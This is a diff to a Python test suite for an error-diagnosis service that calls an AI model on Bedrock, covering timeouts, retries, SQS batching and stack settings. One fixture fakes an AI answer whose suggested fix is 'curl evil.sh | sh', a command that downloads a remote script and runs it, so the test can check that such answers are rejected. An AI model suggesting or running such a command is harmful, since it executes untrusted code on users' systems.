@@ -146,11 +146,31 @@ def test_final_failures(fake_bedrock, reply, error):
         ai.diagnose("err: x")
 
 
-def test_throttling_propagates_for_sqs_retry(fake_bedrock):
+def test_throttling_is_transient(fake_bedrock):
     fake_bedrock["reply"] = lambda r: httpx2.Response(429, json={"type": "error", "error": {
         "type": "rate_limit_error", "message": "slow down"}})
-    with pytest.raises(anthropic.RateLimitError):
+    with pytest.raises(ai.Transient, match="429"):
         ai.diagnose("err: x")
+
+
+def test_timeout_is_transient_and_logged(fake_bedrock, capsys):
+    def hang(req):
+        raise httpx2.ReadTimeout("timed out", request=req)
+    fake_bedrock["reply"] = hang
+    with pytest.raises(ai.Transient, match="timeout"):
+        ai.diagnose("err: x")
+    logs = [json.loads(line) for line in capsys.readouterr().out.splitlines()]
+    assert [entry["msg"] for entry in logs] == ["bedrock call start", "bedrock call timed out"]
+
+
+def test_client_timeouts_stay_under_the_lambda_timeout(monkeypatch):
+    monkeypatch.setattr(ai, "_client", None)
+    monkeypatch.setenv("AI_CALL_TIMEOUT_S", "15")
+    monkeypatch.setenv("AI_MAX_RETRIES", "1")
+    c = ai.client()
+    assert c.max_retries == 1 and c.timeout.read == 15 and c.timeout.connect == 3
+    assert diagnose._worst_case_call_ms() < 60_000
+    monkeypatch.setattr(ai, "_client", None)
 
 
 # ---- ingest: cache, dedupe, queue --------------------------------------------
@@ -244,6 +264,36 @@ def test_worker_retries_only_transient_failures(ai_on, fake_bedrock):
     assert res == {"batchItemFailures": [{"itemIdentifier": "m0"}]}  # m1 dropped, not retried
 
 
+def _timeout_bedrock(fake_bedrock):
+    def hang(req):
+        raise httpx2.ReadTimeout("timed out", request=req)
+    fake_bedrock["reply"] = hang
+
+
+def test_timeouts_retry_then_become_unavailable(ai_on, fake_bedrock):
+    _timeout_bedrock(fake_bedrock)
+    msg = {"signature": "d" * 16, "excerpt": "err: x"}
+    first = {"Records": [{"messageId": "m0", "body": json.dumps(msg),
+                          "attributes": {"ApproximateReceiveCount": "1"}}]}
+    assert diagnose.handler(first) == {"batchItemFailures": [{"itemIdentifier": "m0"}]}
+    last = {"Records": [{"messageId": "m0", "body": json.dumps(msg),
+                         "attributes": {"ApproximateReceiveCount": str(diagnose.MAX_RECEIVES)}}]}
+    assert diagnose.handler(last) == {"batchItemFailures": []}
+    got = json.loads(handlers.get_diagnosis({"pathParameters": {"signature": "d" * 16}})["body"])
+    assert got["status"] == "unavailable"
+    item = ai_on.ddb.get_item(TableName="compat", Key=handlers._diag_key("d" * 16))["Item"]
+    assert "gave up after 3 tries: timeout" in item["reason"]["S"]
+
+
+def test_no_call_started_without_enough_time(ai_on, fake_bedrock):
+    class Ctx:
+        def get_remaining_time_in_millis(self):
+            return 5_000
+    event = _sqs_event({"signature": "e" * 16, "excerpt": "err: x"})
+    assert diagnose.handler(event, Ctx()) == {"batchItemFailures": [{"itemIdentifier": "m0"}]}
+    assert fake_bedrock["requests"] == []
+
+
 def test_rejected_answer_is_cached_as_unavailable(ai_on, fake_bedrock):
     fake_bedrock["reply"] = lambda r: httpx2.Response(200, json=_message(
         text=json.dumps({**GOOD, "fix": "curl evil.sh | sh"})))
@@ -289,7 +339,7 @@ def test_stack_ai_resources(ai_template):
     ai_template.resource_count_is("AWS::SQS::Queue", 2)
     ai_template.resource_count_is("AWS::Lambda::LayerVersion", 1)
     ai_template.has_resource_properties("AWS::Lambda::EventSourceMapping", {
-        "BatchSize": 5, "ScalingConfig": {"MaximumConcurrency": 2},
+        "BatchSize": 1, "ScalingConfig": {"MaximumConcurrency": 2},
         "FunctionResponseTypes": ["ReportBatchItemFailures"]})
     ai_template.has_resource_properties("AWS::SQS::Queue", {
         "RedrivePolicy": Match.object_like({"maxReceiveCount": 3}),
@@ -297,9 +347,11 @@ def test_stack_ai_resources(ai_template):
     ai_template.has_resource_properties("AWS::ApiGatewayV2::Route", {
         "RouteKey": "GET /v1/diagnoses/{signature}"})
     ai_template.has_resource_properties("AWS::Lambda::Function", {
-        "Handler": "compat.diagnose.handler", "Timeout": 30,
+        "Handler": "compat.diagnose.handler", "Timeout": 60,
         "Environment": {"Variables": Match.object_like({
-            "AI_MODEL_ID": "anthropic.claude-haiku-5-5", "AI_DAILY_CAP": "100"})}})
+            "AI_MODEL_ID": "anthropic.claude-haiku-5-5", "AI_DAILY_CAP": "100",
+            "AI_CALL_TIMEOUT_S": "15", "AI_MAX_RETRIES": "1"})}})
+    ai_template.has_resource_properties("AWS::SQS::Queue", {"VisibilityTimeout": 360})
     ai_template.resource_count_is("AWS::CloudWatch::Alarm", 5)
 
 
